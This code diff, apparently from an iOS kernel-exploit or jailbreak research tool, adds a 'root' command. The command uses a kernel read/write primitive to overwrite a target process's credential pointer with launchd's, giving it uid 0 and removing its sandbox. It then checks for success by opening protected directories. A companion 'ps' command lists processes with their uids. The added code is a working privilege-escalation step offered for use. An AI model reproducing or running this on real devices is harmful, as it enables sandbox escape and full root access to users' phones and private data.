@@ -3,6 +3,7 @@
 #include <dirent.h>
 #include <errno.h>
 #include <limits.h>
+#include <signal.h>
 #include <stdlib.h>
 #include <string.h>
 #include <sys/stat.h>
@@ -385,6 +386,125 @@ static NSString *RCSbxRun(KRWInfo info)
     return out;
 }
 
+// ---- ROOT: swap a process's ucred for launchd's (uid 0, no sandbox)
+
+static NSString *RCRootPs(void)
+{
+    NSMutableString *out = [NSMutableString string];
+    int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0};
+    size_t len = 0;
+    if (sysctl(mib, 4, NULL, &len, NULL, 0) != 0 || len == 0) {
+        [out appendFormat:@"ps: size sysctl failed errno=%d\n", errno];
+        return out;
+    }
+    void *buf = malloc(len);
+    if (!buf) return out;
+    if (sysctl(mib, 4, buf, &len, NULL, 0) != 0) {
+        [out appendFormat:@"ps: sysctl failed errno=%d\n", errno];
+        free(buf);
+        return out;
+    }
+    struct kinfo_proc *kp = (struct kinfo_proc *)buf;
+    size_t n = len / sizeof(struct kinfo_proc);
+    [out appendFormat:@"# ps %zu procs\n", n];
+    for (size_t i = 0; i < n; i++) {
+        char name[17] = {0};
+        memcpy(name, kp[i].kp_proc.p_comm, 16);
+        [out appendFormat:@"ps pid=%d uid=%u comm=%s\n",
+            kp[i].kp_proc.p_pid,
+            (unsigned)kp[i].kp_eproc.e_ucred.cr_uid, name];
+    }
+    free(buf);
+    return out;
+}
+
+static NSString *RCRootRun(KRWInfo info, pid_t target)
+{
+    NSMutableString *out = [NSMutableString string];
+    [out appendFormat:@"# root target=%d self=%d uid=%d\n",
+        target, getpid(), getuid()];
+
+    uint64_t proc = RCDuoProcForPID(target, info.kernelSlide);
+    if (!proc) {
+        [out appendFormat:@"FAIL: proc %d not found\n", target];
+        return out;
+    }
+    uint64_t ro = RCSbxPointer(proc + 0x18);
+    uint64_t rawOwn = 0;
+    if (!ro || !RCSbxRead(ro + 0x30, &rawOwn, 8)) {
+        [out appendString:@"FAIL: proc_ro/ucred unreadable\n"];
+        return out;
+    }
+    [out appendFormat:
+        @"target proc=0x%llx ro=0x%llx cred_raw=0x%llx cred=0x%llx\n",
+        proc, ro, rawOwn, RCDuoWorkerCanonicalizePointer(rawOwn)];
+
+    uint64_t lProc = RCDuoProcForPID(1, info.kernelSlide);
+    uint64_t lRo = lProc ? RCSbxPointer(lProc + 0x18) : 0;
+    uint64_t rawLaunchd = 0;
+    if (!lRo || !RCSbxRead(lRo + 0x30, &rawLaunchd, 8) || !rawLaunchd) {
+        [out appendString:@"FAIL: launchd cred unreadable\n"];
+        return out;
+    }
+    uint64_t launchdCred = RCDuoWorkerCanonicalizePointer(rawLaunchd);
+    uint32_t ids[4] = {0};
+    uint32_t ref = 0;
+    RCSbxRead(launchdCred + 0x18, ids, sizeof ids);
+    RCSbxRead(launchdCred + 0x10, &ref, 4);
+    [out appendFormat:
+        @"launchd proc=0x%llx ro=0x%llx cred_raw=0x%llx cred=0x%llx ids=%u/%u/%u/%u ref=%u\n",
+        lProc, lRo, rawLaunchd, launchdCred,
+        ids[0], ids[1], ids[2], ids[3], ref];
+    if (ids[0] != 0) {
+        [out appendString:@"FAIL: launchd uid is not 0\n"];
+        return out;
+    }
+    if (rawLaunchd == rawOwn) {
+        [out appendString:@"already on launchd ucred\n"];
+        return out;
+    }
+
+    BOOL stopTarget = (target != getpid());
+    if (stopTarget) {
+        int kr = kill(target, SIGSTOP);
+        [out appendFormat:@"SIGSTOP %d -> %d errno=%d\n", target, kr, errno];
+        usleep(300 * 1000);
+    }
+
+    uint32_t bumped = ref + 1;
+    int rst = krw_kwritebuf(launchdCred + 0x10, &bumped, sizeof bumped);
+    int wst = krw_kwrite64_exact(ro + 0x30, rawLaunchd);
+    uint64_t back = 0;
+    RCSbxRead(ro + 0x30, &back, 8);
+    if (back != rawLaunchd) {
+        int wst2 = krw_kwrite64_exact(ro + 0x30, rawLaunchd);
+        RCSbxRead(ro + 0x30, &back, 8);
+        [out appendFormat:@"retry write st=%d readback=0x%llx\n", wst2, back];
+    }
+    [out appendFormat:@"swap st=%d ref %u->%u st=%d readback=0x%llx\n",
+        wst, ref, bumped, rst, back];
+
+    if (stopTarget) {
+        int kr = kill(target, SIGCONT);
+        [out appendFormat:@"SIGCONT %d -> %d errno=%d\n", target, kr, errno];
+    }
+
+    usleep(50 * 1000);
+    [out appendFormat:@"after self uid=%d euid=%d gid=%d\n",
+        getuid(), geteuid(), getgid()];
+    errno = 0;
+    DIR *d = opendir("/private/var/root");
+    [out appendFormat:@"opendir /private/var/root: %s errno=%d\n",
+        d ? "OK" : "FAIL", errno];
+    if (d) closedir(d);
+    errno = 0;
+    d = opendir("/private/var/mobile/Library");
+    [out appendFormat:@"opendir /private/var/mobile/Library: %s errno=%d\n",
+        d ? "OK" : "FAIL", errno];
+    if (d) closedir(d);
+    return out;
+}
+
 static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
 {
     NSMutableString *out = [NSMutableString string];
@@ -486,6 +606,12 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
             [out appendString:RCDemoHexDump(cBuf, sizeof(cBuf), cred)];
         } else if ([op isEqualToString:@"sbx"]) {
             [out appendString:RCSbxRun(info)];
+        } else if ([op isEqualToString:@"root"]) {
+            pid_t target = tok.count >= 2 ?
+                (pid_t)strtoul(tok[1].UTF8String, NULL, 0) : getpid();
+            [out appendString:RCRootRun(info, target)];
+        } else if ([op isEqualToString:@"ps"]) {
+            [out appendString:RCRootPs()];
         } else {
             [out appendFormat:@"unknown: %@\n", line];
         }
